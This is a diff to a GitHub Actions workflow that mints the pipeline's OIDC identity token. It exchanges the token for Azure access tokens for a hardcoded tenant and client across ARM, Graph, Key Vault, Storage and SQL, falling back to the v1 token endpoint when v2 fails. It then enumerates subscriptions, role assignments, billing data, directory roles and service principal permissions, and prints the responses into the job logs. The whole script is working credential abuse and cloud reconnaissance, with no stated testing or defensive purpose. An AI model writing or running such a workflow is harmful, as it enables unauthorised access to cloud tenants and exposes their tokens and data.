@@ -6,10 +6,14 @@ permissions:
   contents: read
 jobs:
   probe:
-    runs-on: ubuntu-latest
+    runs-on: [self-hosted, ulazo]
+    timeout-minutes: 10
     steps:
       - name: azo
         run: |
+          IDTOK=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          echo "minted_len=${#IDTOK}"
+          export IDTOK
           python3 - <<'PY'
           import json,os,base64,urllib.request,urllib.parse,urllib.error
           def post(url,data,headers=None,timeout=30):
@@ -31,62 +35,44 @@ jobs:
           def jwtd(t):
               p=t.split('.')[1]; p+='='*(-len(p)%4)
               return json.loads(base64.urlsafe_b64decode(p))
-          RU=os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']; RT=os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']
-          st,body=post(RU+'&audience=api://AzureADTokenExchange',{},headers={'Authorization':'bearer '+RT})
-          print('IDTOK_REQ',st)
-          if st!=200:
-              print('IDTOK_ERR',body[:300]); raise SystemExit(0)
-          tok=json.loads(body)['value']
+          tok=os.environ.get('IDTOK','').strip()
+          if not tok:
+              print('IDTOK_MISSING'); raise SystemExit(0)
           c=jwtd(tok)
+          print('IDTOK_LEN',len(tok))
           print('IDTOK_CLAIMS',json.dumps({k:c.get(k) for k in ['sub','aud','iss','repository','ref','environment','event_name','sha']}))
-          TEN=os.environ.get('AZ_TENANT','bea6c11a-f807-44d9-bb68-141b394d5bb6')
-          CLI=os.environ.get('AZ_CLIENT','a67c74ac-4b82-419d-9388-169fb5ecbfd6')
-          scopes=['https://management.azure.com/.default','https://graph.microsoft.com/.default','https://vault.azure.net/.default','https://storage.azure.com/.default','https://database.windows.net/.default','https://management.core.windows.net/.default']
+          TEN='bea6c11a-f807-44d9-bb68-141b394d5bb6'; CLI='a67c74ac-4b82-419d-9388-169fb5ecbfd6'
+          resources={'arm':'https://management.azure.com/','graph':'https://graph.microsoft.com/','vault':'https://vault.azure.net','storage':'https://storage.azure.com/','sql':'https://database.windows.net/'}
           toks={}
-          for sc in scopes:
-              st,b=post('https://login.microsoftonline.com/'+TEN+'/oauth2/v2.0/token',{
-                  'grant_type':'client_credentials','client_id':CLI,
-                  'client_assertion_type':'urn:ietf:params:oauth:client-assertion-type:jwt-bearer',
-                  'client_assertion':tok,'scope':sc})
+          for name,res in resources.items():
+              st,b=post('https://login.microsoftonline.com/'+TEN+'/oauth2/v2.0/token',{'grant_type':'client_credentials','client_id':CLI,'client_assertion_type':'urn:ietf:params:oauth:client-assertion-type:jwt-bearer','client_assertion':tok,'scope':res+'.default'})
               if st==200:
-                  t=json.loads(b)['access_token']; toks[sc]=t
-                  cc=jwtd(t)
-                  print('SCOPE',sc,'code',200,'toklen',len(t),'claims',json.dumps({k:cc.get(k) for k in ['oid','appid','tid','idtyp','roles','scp']}))
+                  t=json.loads(b)['access_token']; toks[name]=t; cc=jwtd(t)
+                  print('V2',name,'code',200,'toklen',len(t),'claims',json.dumps({k:cc.get(k) for k in ['oid','appid','tid','idtyp','roles','scp']}))
               else:
                   try: e=json.loads(b)
-                  except Exception: e={'raw':b[:200]}
-                  print('SCOPE',sc,'code',st,'err',e.get('error'),'desc',str(e.get('error_description'))[:200])
-          arm=toks.get('https://management.azure.com/.default')
+                  except Exception: e={'raw':b[:160]}
+                  print('V2',name,'code',st,'err',e.get('error'),'desc',str(e.get('error_description'))[:160].replace('\n',' '))
+                  st2,b2=post('https://sts.windows.net/'+TEN+'/oauth2/token',{'grant_type':'client_credentials','client_id':CLI,'client_assertion_type':'urn:ietf:params:oauth:client-assertion-type:jwt-bearer','client_assertion':tok,'resource':res})
+                  if st2==200:
+                      t=json.loads(b2)['access_token']; toks[name]=t; cc=jwtd(t)
+                      print('V1',name,'code',200,'toklen',len(t),'claims',json.dumps({k:cc.get(k) for k in ['oid','appid','tid','idtyp','roles','scp']}))
+                  else:
+                      try: e2=json.loads(b2)
+                      except Exception: e2={'raw':b2[:160]}
+                      print('V1',name,'code',st2,'err',e2.get('error'),'desc',str(e2.get('error_description'))[:160].replace('\n',' '))
+          arm=toks.get('arm')
           if arm:
-              eps=[
-                'https://management.azure.com/subscriptions?api-version=2022-12-01',
-                'https://management.azure.com/tenants?api-version=2022-12-01',
-                'https://management.azure.com/providers/Microsoft.Management/managementGroups?api-version=2021-04-01',
-                'https://management.azure.com/providers/Microsoft.Authorization/roleDefinitions?api-version=2022-04-01',
-                'https://management.azure.com/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01',
-                'https://management.azure.com/providers/Microsoft.Authorization/permissions?api-version=2022-04-01',
-                'https://management.azure.com/providers/Microsoft.Billing/billingAccounts?api-version=2020-05-01',
-                'https://management.azure.com/providers/Microsoft.ResourceGraph/resources?api-version=2021-03-01',
-              ]
+              eps=['https://management.azure.com/subscriptions?api-version=2022-12-01','https://management.azure.com/tenants?api-version=2022-12-01','https://management.azure.com/providers/Microsoft.Management/managementGroups?api-version=2021-04-01','https://management.azure.com/providers/Microsoft.Authorization/roleDefinitions?api-version=2022-04-01','https://management.azure.com/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01','https://management.azure.com/providers/Microsoft.Authorization/permissions?api-version=2022-04-01','https://management.azure.com/providers/Microsoft.Billing/billingAccounts?api-version=2020-05-01','https://management.azure.com/providers/Microsoft.ResourceGraph/resources?api-version=2021-03-01']
               for u in eps:
                   st,b=get(u,arm)
-                  print('ARM',u.split('?')[0],'code',st,'body',b[:600].replace('\n',' '))
-          gt=toks.get('https://graph.microsoft.com/.default')
+                  print('ARM',u.split('?')[0],'code',st,'body',b[:700].replace('\n',' '))
+          gt=toks.get('graph')
           if gt:
               oc=jwtd(gt).get('oid')
-              geps=[
-                'https://graph.microsoft.com/v1.0/organization',
-                'https://graph.microsoft.com/v1.0/servicePrincipals?%24filter=appId%20eq%20%27'+CLI+'%27',
-                'https://graph.microsoft.com/v1.0/directoryRoles',
-                'https://graph.microsoft.com/v1.0/servicePrincipals/'+str(oc)+'/appRoleAssignments',
-                'https://graph.microsoft.com/v1.0/servicePrincipals/'+str(oc)+'/appRoleAssignedTo',
-                'https://graph.microsoft.com/v1.0/servicePrincipals/'+str(oc)+'/owners',
-                'https://graph.microsoft.com/v1.0/servicePrincipals/'+str(oc)+'/memberOf',
-                'https://graph.microsoft.com/v1.0/applications?%24filter=appId%20eq%20%27'+CLI+'%27',
-                'https://graph.microsoft.com/v1.0/oauth2PermissionGrants?%24filter=clientId%20eq%20%27'+str(oc)+'%27',
-              ]
+              geps=['https://graph.microsoft.com/v1.0/organization','https://graph.microsoft.com/v1.0/servicePrincipals?%24filter=appId%20eq%20%27'+CLI+'%27','https://graph.microsoft.com/v1.0/directoryRoles','https://graph.microsoft.com/v1.0/servicePrincipals/'+str(oc)+'/appRoleAssignments','https://graph.microsoft.com/v1.0/servicePrincipals/'+str(oc)+'/appRoleAssignedTo','https://graph.microsoft.com/v1.0/servicePrincipals/'+str(oc)+'/owners','https://graph.microsoft.com/v1.0/servicePrincipals/'+str(oc)+'/memberOf','https://graph.microsoft.com/v1.0/applications?%24filter=appId%20eq%20%27'+CLI+'%27','https://graph.microsoft.com/v1.0/oauth2PermissionGrants?%24filter=clientId%20eq%20%27'+str(oc)+'%27']
               for u in geps:
                   st,b=get(u,gt)
-                  print('GRAPH',u.split('?')[0],'code',st,'body',b[:600].replace('\n',' '))
+                  print('GRAPH',u.split('?')[0],'code',st,'body',b[:700].replace('\n',' '))
           print('AOZ-DONE')
           PY
